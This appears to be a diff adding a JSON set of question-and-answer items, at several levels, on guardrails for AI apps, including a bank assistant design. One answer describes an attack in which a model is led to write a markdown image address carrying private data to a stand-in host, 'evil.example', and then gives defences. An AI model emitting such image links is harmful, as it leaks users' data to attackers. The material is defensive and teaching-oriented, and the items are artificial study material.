@@ -1,0 +1,10 @@
+[
+  { "level": "basic", "question": "What are guardrails in an AI app?",
+    "answer": "**Checks in ordinary code** around the model. Before it: length, secrets, private data. Around tools: who may do what. After it: leaked rules, links, format, sources.\n\nThey're needed because a prompt is only a request, while code runs every time." },
+  { "level": "intermediate", "question": "How can an AI answer leak data through an image?",
+    "answer": "If the page shows markdown images, the browser loads them **without a click**. An attacker gets the model to write an image address with private data in it, such as `https://evil.example/x.png?d=...`. Loading the image sends the data.\n\nTo prevent it: show plain text or remove images, allow links only to exact hosts, and add a content security policy that limits where images may come from." },
+  { "level": "scenario", "question": "After you added a guard, honest users complain that their messages are blocked. What do you do?",
+    "answer": "I look at the **codes** in the log to see which rule fires, and collect harmless examples with the users' permission. They become \"must not touch\" tests.\n\nThen I make the rule narrower, or change its reaction from block to remove or flag. I compare both numbers before and after: false alarms and missed cases. For real secrets, I accept a few false alarms. For a vague suspicion, I don't." },
+  { "level": "engineering", "question": "Design the guards for an assistant in a bank's app.",
+    "answer": "**Input:** length and rate limits, card numbers and codes removed before anything is stored, pasted passwords refused.\n\n**Tools:** the customer comes from the session, reading and changing are separate tools, and payments need a confirmation outside the chat. Each rule sits in the tool itself.\n\n**Output:** a marker for leaked rules, links only to the bank's hosts, no images, and amounts only from tool results.\n\nSecurity checks **fail closed**. Logs hold codes and counts. Each guard has tests for hits, for harmless texts and for known misses, and I watch the rate of blocked messages." }
+]
